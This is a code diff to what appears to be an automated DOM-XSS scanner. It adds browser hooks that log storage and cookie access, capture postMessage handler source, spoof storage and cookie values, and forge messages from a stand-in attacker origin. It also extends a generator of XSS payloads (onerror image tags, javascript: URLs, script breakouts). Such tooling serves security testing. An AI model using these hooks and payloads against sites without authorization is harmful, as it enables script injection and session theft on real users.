@@ -96,6 +96,42 @@ HOOK_JS = r"""
     } catch (e) {}
   };
   window.__xtn = window.__xtn || [];
+  window.__xtm = window.__xtm || [];
+  window.__xts = window.__xts || {l: [], e: [], c: false};
+  try {
+    const gi = Storage.prototype.getItem;
+    Storage.prototype.getItem = function (k) {
+      try {
+        const kind = (this === window.sessionStorage) ? 'e' : 'l';
+        const n = String(k);
+        if (window.__xts[kind].indexOf(n) < 0 && window.__xts[kind].length < 40)
+          window.__xts[kind].push(n);
+      } catch (e) {}
+      return gi.apply(this, arguments);
+    };
+  } catch (e) {}
+  try {
+    const cd = Object.getOwnPropertyDescriptor(Document.prototype, 'cookie');
+    if (cd && cd.get && cd.configurable) {
+      Object.defineProperty(Document.prototype, 'cookie', {
+        get() { try { window.__xts.c = true; } catch (e) {} return cd.get.call(this); },
+        set(v) { return cd.set.call(this, v); }, configurable: true, enumerable: cd.enumerable});
+    }
+  } catch (e) {}
+  try {
+    const ael = EventTarget.prototype.addEventListener;
+    EventTarget.prototype.addEventListener = function (t, fn) {
+      try {
+        if (t === 'message' && this === window && window.__xtm.length < 12) {
+          const src = (typeof fn === 'function') ? Function.prototype.toString.call(fn)
+            : (fn && typeof fn.handleEvent === 'function'
+               ? Function.prototype.toString.call(fn.handleEvent) : '');
+          if (src) window.__xtm.push(src.slice(0, 8000));
+        }
+      } catch (e) {}
+      return ael.apply(this, arguments);
+    };
+  } catch (e) {}
   try {
     ['get', 'getAll', 'has'].forEach((m) => {
       const o = URLSearchParams.prototype[m];
@@ -115,6 +151,8 @@ HOOK_JS = r"""
   wrapSetter(Element.prototype, 'outerHTML', 'outerHTML');
   try { wrapSetter(ShadowRoot.prototype, 'innerHTML', 'innerHTML'); } catch (e) {}
   wrapMethod(Element.prototype, 'insertAdjacentHTML', 'insertAdjacentHTML', 1);
+  try { if (Element.prototype.setHTMLUnsafe) wrapMethod(Element.prototype, 'setHTMLUnsafe', 'innerHTML', 0); } catch (e) {}
+  try { if (window.ShadowRoot && ShadowRoot.prototype.setHTMLUnsafe) wrapMethod(ShadowRoot.prototype, 'setHTMLUnsafe', 'innerHTML', 0); } catch (e) {}
   wrapMethod(Document.prototype, 'write', 'document.write', 0);
   wrapMethod(Document.prototype, 'writeln', 'document.writeln', 0);
   wrapMethod(Range.prototype, 'createContextualFragment', 'createContextualFragment', 0);
@@ -126,14 +164,14 @@ HOOK_JS = r"""
   try {
     const of = window.fetch;
     if (typeof of === 'function') window.fetch = function (i) {
-      try { rec('fetch', (typeof i === 'string') ? i : (i && i.url)); } catch (e) {}
+      try { rec('fetch', (typeof i === 'string') ? i : (i && (i.url || i.href))); } catch (e) {}
       return of.apply(this, arguments);
     };
   } catch (e) {}
   try {
     const xo = XMLHttpRequest.prototype.open;
     XMLHttpRequest.prototype.open = function (m, u) {
-      try { rec('xhr.open', u); } catch (e) {}
+      try { rec('xhr.open', (typeof u === 'string') ? u : (u && u.href)); } catch (e) {}
       return xo.apply(this, arguments);
     };
   } catch (e) {}
@@ -352,6 +390,40 @@ def mine_origin_hints(text, limit=4):
     return out
 
 
+HANDLER_HOST_RE = re.compile(
+    r"""https?\??:(?:\\?/){2}((?:[A-Za-z0-9\-]+\\?\.)+[A-Za-z]{2,10})"""
+    r"""|["'`]((?:[A-Za-z0-9\-]+\.)+(?:com|org|net|gov|edu|io|int|mil|co|app|dev|[a-z]{2}))["'`]""")
+
+
+ORIGIN_IDENT_RE = re.compile(
+    r"""origin\s*\.\s*(?:match|search|indexOf|includes|startsWith|endsWith)\(\s*([A-Za-z_$][\w$.]{0,60})\s*[,)]"""
+    r"""|([A-Za-z_$][\w$.]{0,60})\s*\.\s*(?:test|exec|indexOf|includes|has)\(\s*[\w$.]*origin\b"""
+    r"""|origin\s*[!=]==?\s*([A-Za-z_$][\w$.]{0,60})"""
+    r"""|([A-Za-z_$][\w$.]{0,60})\s*[!=]==?\s*[\w$.]*\borigin\b""")
+
+
+def mine_handler_hosts(text, limit=4, page_text=""):
+    out = mine_origin_hints(text, limit)
+    if "origin" not in (text or ""):
+        return out
+
+    def take(blob):
+        for m in HANDLER_HOST_RE.finditer(blob):
+            h = (m.group(1) or m.group(2) or "").replace("\\", "").strip(".").lower()
+            if h and h not in out and len(out) < limit:
+                out.append(h)
+
+    take(text)
+    if page_text:
+        for m in ORIGIN_IDENT_RE.finditer(text):
+            ident = (m.group(1) or m.group(2) or m.group(3) or m.group(4) or "").split(".")[-1]
+            if not ident or ident in ("origin", "location", "window", "self", "null"):
+                continue
+            for d in re.finditer(r"\b%s\s*[=:]\s*([^;\n]{1,400})" % re.escape(ident), page_text):
+                take(d.group(1))
+    return out
+
+
 def msg_origins(url, hints=None):
     host = (urlsplit(url).hostname or "target").lower()
     out = ["https://xpars-origin.invalid", "https://%s.xpars-origin.invalid" % host,
@@ -364,11 +436,262 @@ def msg_origins(url, hints=None):
 
 
 ATTACKER = "https://xpars-origin.invalid"
+MSG_STD_KEYS = ("type", "data", "message", "text", "html", "url", "content")
+MSG_SKIP_PROPS = frozenset((
+    "data", "origin", "source", "length", "match", "includes", "indexOf", "startsWith",
+    "endsWith", "search", "test", "parse", "stringify", "write", "writeln", "innerHTML",
+    "outerHTML", "log", "debug", "warn", "error", "call", "apply", "bind", "prototype",
+    "toString", "split", "join", "slice", "substr", "substring", "replace", "trim",
+    "push", "pop", "forEach", "map", "filter", "keys", "values", "location", "href",
+    "document", "window", "console", "body", "head", "getElementById", "querySelector",
+    "createElement", "appendChild", "addEventListener", "removeEventListener", "target",
+    "ports", "lastEventId", "preventDefault", "stopPropagation", "then", "catch", "JSON",
+    "postMessage", "parent", "top", "self", "hostname", "protocol", "toLowerCase",
+    "toUpperCase", "hasOwnProperty", "constructor", "eval", "setTimeout", "exec"))
+MSG_PROP_RE = re.compile(r"\.\s*([A-Za-z_$][\w$]{0,30})\b(?!\s*\()")
+MSG_KEY_RE = re.compile(r"""\[\s*["']([A-Za-z_$][\w$\-]{0,30})["']\s*\]""")
+MSG_CMP_RE = re.compile(
+    r"""([A-Za-z_$][\w$]{0,30})\s*(?:\]\s*)?(?:===?|!==?)\s*["']([^"'\n]{1,40})["']"""
+    r"""|["']([^"'\n]{1,40})["']\s*(?:===?|!==?)\s*(?:[\w$.]+\.)?([A-Za-z_$][\w$]{0,30})\b""")
+MSG_CASE_RE = re.compile(r"""\bcase\s+["']([^"'\n]{1,40})["']\s*:""")
+MSG_SWITCH_RE = re.compile(r"\bswitch\s*\(\s*(?:[\w$.]+\.)?([A-Za-z_$][\w$]{0,30})\s*\)")
+MSG_DENY_RE = re.compile(
+    r"delete|remove|destroy|logout|log.?out|sign.?out|unsubscribe|deactivate|cancel|purchase"
+    r"|checkout|buy|pay|transfer|submit|send|approve|reject|save|update|create|upload|reset"
+    r"|revoke|sil|kaldir|cikis|gonder|onayla|iptal|kaydet|odeme", re.IGNORECASE)
+MSG_SLOT = "\x00"
+MSG_SHAPES_MAX = 10
+
+
+def mine_msg_shapes(sources):
+    text = "\n".join(sources or [])[:40000]
+    if not text:
+        return []
+    props = []
+    bare = re.sub(r"\"[^\"\n]*\"|'[^'\n]*'|/(?:\\.|[^/\n\\])+/[gimsuy]*", "''", text)
+    for m in list(MSG_PROP_RE.finditer(bare)) + list(MSG_KEY_RE.finditer(text)):
+        p = m.group(1)
+        if p not in MSG_SKIP_PROPS and p not in props:
+            props.append(p)
+    pairs = []
+    for m in MSG_CMP_RE.finditer(text):
+        k, v = (m.group(1), m.group(2)) if m.group(1) else (m.group(4), m.group(3))
+        if k and k not in ("origin", "typeof") and (k, v) not in pairs \
+                and not MSG_DENY_RE.search(v):
+            pairs.append((k, v))
+    sw = [m.group(1) for m in MSG_SWITCH_RE.finditer(text)]
+    for m in MSG_CASE_RE.finditer(text):
+        if MSG_DENY_RE.search(m.group(1)):
+            continue
+        for k in (sw or ["type", "action"])[:2]:
+            if (k, m.group(1)) not in pairs:
+                pairs.append((k, m.group(1)))
+    keys = list(dict.fromkeys(props[:14] + list(MSG_STD_KEYS)))
+    for k, _ in pairs:
+        if k not in keys and k not in MSG_SKIP_PROPS:
+            keys.append(k)
+    extra = [k for k in keys if k not in MSG_STD_KEYS]
+    shapes = []
+    if extra:
+        shapes.append({k: MSG_SLOT for k in keys})
+    for k, v in pairs:
+        sh = {x: MSG_SLOT for x in keys}
+        sh[k] = v
+        if sh not in shapes:
+            shapes.append(sh)
+        if len(shapes) >= MSG_SHAPES_MAX:
+            break
+    return shapes
+
+
+def fill_shape(shape, value):
+    return {k: (value if v == MSG_SLOT else v) for k, v in shape.items()}
+
+
+STORE_INFO_JS = r"""
+() => {
+  const out = {l: [], e: [], c: [], cread: false, text: '', srcs: []};
+  try { const x = window.__xts || {}; out.l = (x.l || []).slice(); out.e = (x.e || []).slice();
+        out.cread = !!x.c; } catch (e) {}
+  try { for (const k of Object.keys(localStorage)) if (out.l.indexOf(k) < 0) out.l.push(k); } catch (e) {}
+  try { for (const k of Object.keys(sessionStorage)) if (out.e.indexOf(k) < 0) out.e.push(k); } catch (e) {}
+  out.vals = {l: {}, e: {}};
+  try { for (const k of out.l.slice(0, 40)) { const v = localStorage.getItem(k);
+        if (typeof v === 'string' && v.length <= 4000) out.vals.l[k] = v; } } catch (e) {}
+  try { for (const k of out.e.slice(0, 40)) { const v = sessionStorage.getItem(k);
+        if (typeof v === 'string' && v.length <= 4000) out.vals.e[k] = v; } } catch (e) {}
+  try { for (const p of (document.cookie || '').split(/;\s*/)) { const n = p.split('=')[0];
+        if (n && out.c.indexOf(n) < 0) out.c.push(n); } } catch (e) {}
+  try {
+    let t = '';
+    for (const s of document.scripts) {
+      if (s.src) { if (out.srcs.length < 40) out.srcs.push(s.src); }
+      else if (t.length < 120000) t += (s.textContent || '') + '\n';
+    }
+    out.text = t.slice(0, 120000);
+  } catch (e) {}
+  return out;
+}
+"""
+STORE_METHODS = ("getItem", "setItem", "removeItem", "clear", "key", "length")
+STORE_PROP_RE = re.compile(
+    r"""\b(local|session)Storage\s*(?:\.\s*(?:getItem\s*\(\s*["']([^"'\n]{1,60})["']"""
+    r"""|([A-Za-z_$][\w$]*))|\[\s*["']([^"'\n]{1,60})["']\s*\])""")
+COOKIE_NAME_RE = re.compile(r"""[cC]ookie[\w$]*\s*\(\s*["']([\w.\-]{1,60})["']""")
+CALL_ARG_RE = re.compile(r"""[\w$\])]\s*\(\s*["']([A-Za-z_][\w.\-]{1,40})["']\s*[,)]""")
+STORE_KEYS_MAX = 25
+COOKIE_KEYS_MAX = 60
+
+
+def store_keys(info, texts=()):
+    info = info or {}
+    out = {"l": [], "e": [], "c": []}
+    for kind in ("l", "e", "c"):
+        for k in info.get(kind) or []:
+            if isinstance(k, str) and k and k not in out[kind]:
+                out[kind].append(k)
+    blob = "\n".join([info.get("text") or ""] + [t for t in texts if t])
+    for m in STORE_PROP_RE.finditer(blob):
+        kind = "l" if m.group(1) == "local" else "e"
+        k = m.group(2) or m.group(3) or m.group(4)
+        if k and k not in STORE_METHODS and k not in out[kind]:
+            out[kind].append(k)
+    if info.get("cread") or "cookie" in blob.lower():
+        for m in COOKIE_NAME_RE.finditer(blob):
+            if m.group(1) not in out["c"]:
+                out["c"].append(m.group(1))
+    if info.get("cread"):
+        for m in CALL_ARG_RE.finditer(blob):
+            if len(out["c"]) >= COOKIE_KEYS_MAX:
+                break
+            if m.group(1) not in out["c"]:
+                out["c"].append(m.group(1))
+    if not info.get("cread") and "cookie" not in blob.lower():
+        out["c"] = []
+    return {k: v[:(COOKIE_KEYS_MAX if k == "c" else STORE_KEYS_MAX)] for k, v in out.items()}
+
+
+STORE_JS = r"""
+(S) => {
+  const own = (o, k) => Object.prototype.hasOwnProperty.call(o, k);
+  const wrap = (prop, kind) => {
+    try {
+      const real = window[prop];
+      const vals = S[kind] || {};
+      if (!Object.keys(vals).length) return;
+      const px = new Proxy(real, {
+        get(t, k) {
+          if (k === 'getItem') return function (n) {
+            n = String(n); return own(vals, n) ? vals[n] : t.getItem(n); };
+          if (typeof k === 'string' && own(vals, k)) return vals[k];
+          const v = Reflect.get(t, k);
+          return (typeof v === 'function') ? v.bind(t) : v;
+        },
+        set(t, k, v) { try { t.setItem(k, v); } catch (e) {} return true; },
+        has(t, k) { return (typeof k === 'string' && own(vals, k)) || Reflect.has(t, k); },
+        deleteProperty(t, k) { try { t.removeItem(k); } catch (e) {} return true; }
+      });
+      Object.defineProperty(window, prop, {get: () => px, configurable: true});
+    } catch (e) {}
+  };
+  wrap('localStorage', 'l');
+  wrap('sessionStorage', 'e');
+  try {
+    const cv = S.c || {};
+    if (Object.keys(cv).length) {
+      const d = Object.getOwnPropertyDescriptor(Document.prototype, 'cookie');
+      Object.defineProperty(document, 'cookie', {
+        get() {
+          let parts = [];
+          try { const r = d.get.call(document); parts = r ? r.split(/;\s*/) : []; } catch (e) {}
+          const keep = parts.filter((p) => !own(cv, p.split('=')[0]));
+          for (const k in cv) keep.unshift(k + '=' + cv[k]);
+          return keep.join('; ');
+        },
+        set(v) { try { d.set.call(document, v); } catch (e) {} }, configurable: true});
+    }
+  } catch (e) {}
+}
+"""
+
+
+JSON_PROP_RE = re.compile(r"\.\s*([A-Za-z_$][\w$]{0,30})\b(?!\s*\()")
+JSON_NEAR = 160
+
+
+def json_props(text, limit=30):
+    out = []
+    bare = re.sub(r"\"[^\"\n]*\"|'[^'\n]*'", "''", (text or "")[:400000])
+    for m in JSON_PROP_RE.finditer(bare):
+        p = m.group(1)
+        if p not in MSG_SKIP_PROPS and p not in out:
+            out.append(p)
+            if len(out) >= limit:
+                break
+    return out
+
+
+def _json_leaves(v, depth=0):
+    if isinstance(v, str):
+        return MSG_SLOT
+    if depth < 6 and isinstance(v, dict):
+        return {k: _json_leaves(x, depth + 1) for k, x in list(v.items())[:60]}
+    if depth < 6 and isinstance(v, list):
+        return [_json_leaves(x, depth + 1) for x in v[:20]] or [MSG_SLOT]
+    return v
+
+
+def store_template(current, props, info, kind, name):
+    if isinstance(current, str) and current[:1] in "{[":
+        try:
+            tpl = _json_leaves(json.loads(current))
+            if json.dumps(MSG_SLOT)[1:-1] in json.dumps(tpl):
+                return tpl
+        except Exception:
+            pass
+    blob = (info or {}).get("text") or ""
+    i = blob.find(name)
+    while i >= 0:
+        if "JSON.parse" in blob[max(0, i - JSON_NEAR):i + JSON_NEAR]:
+            return {p: MSG_SLOT for p in (props or ["value"])}
+        i = blob.find(name, i + 1)
+    return None
+
+
+def _fill(tpl, value):
+    if tpl == MSG_SLOT:
+        return value
+    if isinstance(tpl, dict):
+        return {k: _fill(v, value) for k, v in tpl.items()}
+    if isinstance(tpl, list):
+        return [_fill(v, value) for v in tpl]
+    return tpl
+
+
+def store_value(tpl, value):
+    if tpl is None:
+        return value
+    return json.dumps(_fill(tpl, value))
+
+
+def store_script(spec):
+    return "(%s)(%s);" % (STORE_JS.strip(), json.dumps(spec))
+
+
+MSG_RAW_JS = (
+    "(items)=>{for(const [v,og] of items){try{window.dispatchEvent(new MessageEvent("
+    "'message',{data:v,origin:og,source:window}));}catch(e){}}}")
 ATTACKER_HOST = "xpars-origin.invalid"
-ATTACKER_JS_RE = re.compile(r"^https?://(?:[^/?#]*[.@])?xpars-origin\.invalid/"
-                            r"([A-Za-z0-9]{6,40})(?:\.js|\.html|/[^?#]*)?(?:[?#]|$)")
+ATTACKER_ANY_RE = re.compile(r"^https?://(?:[^/?#]*[.@])?xpars-origin\.invalid(?::\d+)?(?:[/?#]|$)")
+ATTACKER_JS_RE = re.compile(r"^https?://(?:[^/?#]*[.@])?xpars-origin\.invalid(?::\d+)?/"
+                            r"[^#]*?(xq[0-9a-f]{6,24}qx)")
 SCRIPT_URL_SINKS = ("src", "setAttribute:src", "setAttribute:href")
 FETCH_SINKS = ("fetch", "xhr.open")
+
+
+def attacker_page(target):
+    return ("<!doctype html><html><head><meta name=referrer content=unsafe-url></head>"
+            "<body><script>location.href=%s;</script></body></html>" % json.dumps(target))
 
 
 def attacker_js(url, rtype="script"):
@@ -382,6 +705,24 @@ def attacker_js(url, rtype="script"):
     return None
 
 
+def payload_family(sink):
+    if sink in FETCH_SINKS:
+        return "fetch"
+    if sink == "base.href":
+        return "base"
+    if sink in SCRIPT_URL_SINKS:
+        return "script"
+    return ""
+
+
+PARSE_ERRORS = ("is not valid JSON", "Unexpected token", "Unexpected end of JSON",
+                "JSON.parse", "Unexpected non-whitespace")
+
+
+def parse_error(sink, snippet):
+    return sink == "pageerror" and any(x in (snippet or "") for x in PARSE_ERRORS)
+
+
 def sink_class(sink):
     if sink in HTML_SINKS:
         return "html"
@@ -390,8 +731,17 @@ def sink_class(sink):
     return "url"
 
 
+SELECTOR_ERROR = "unrecognized expression"
+
+
+def selector_error(sink, snippet):
+    return sink == "pageerror" and SELECTOR_ERROR in (snippet or "")
+
+
 def exploit_payloads(sink, snippet, canary, m):
     a = "alert(/%s/.source)" % m
+    if selector_error(sink, snippet):
+        return ["<img src=x onerror=%s>" % a, "<svg onload=%s>" % a]
     cls = sink_class(sink)
     if cls == "url":
         out = ["javascript:%s" % a, "javascript:%s//" % a,
@@ -427,6 +777,12 @@ def exploit_payloads(sink, snippet, canary, m):
             out.insert(0, "'><img src=x onerror=%s>" % a)
         if re.search(r"(?:href|src|action|formaction)\s*=\s*[\"']?$", seg, re.IGNORECASE):
             out.insert(0, "javascript:%s" % a)
+        if re.match(r"<script\b", seg, re.IGNORECASE):
+            q = '"' if seg.count('"') % 2 == 1 else ("'" if seg.count("'") % 2 == 1 else "")
+            out.insert(0, "%s></script><img src=x onerror=%s>" % (q, a))
+            if re.search(r"\bsrc\s*=\s*[\"']?$", seg, re.IGNORECASE):
+                out.insert(0, "data:text/javascript,%s" % a)
+                out.insert(0, "https://%s/%s.js" % (ATTACKER_HOST, m))
     low = pre.lower()
     for tag in ("textarea", "title", "noscript", "style", "xmp"):
         if low.rfind("<" + tag) > low.rfind("</" + tag):
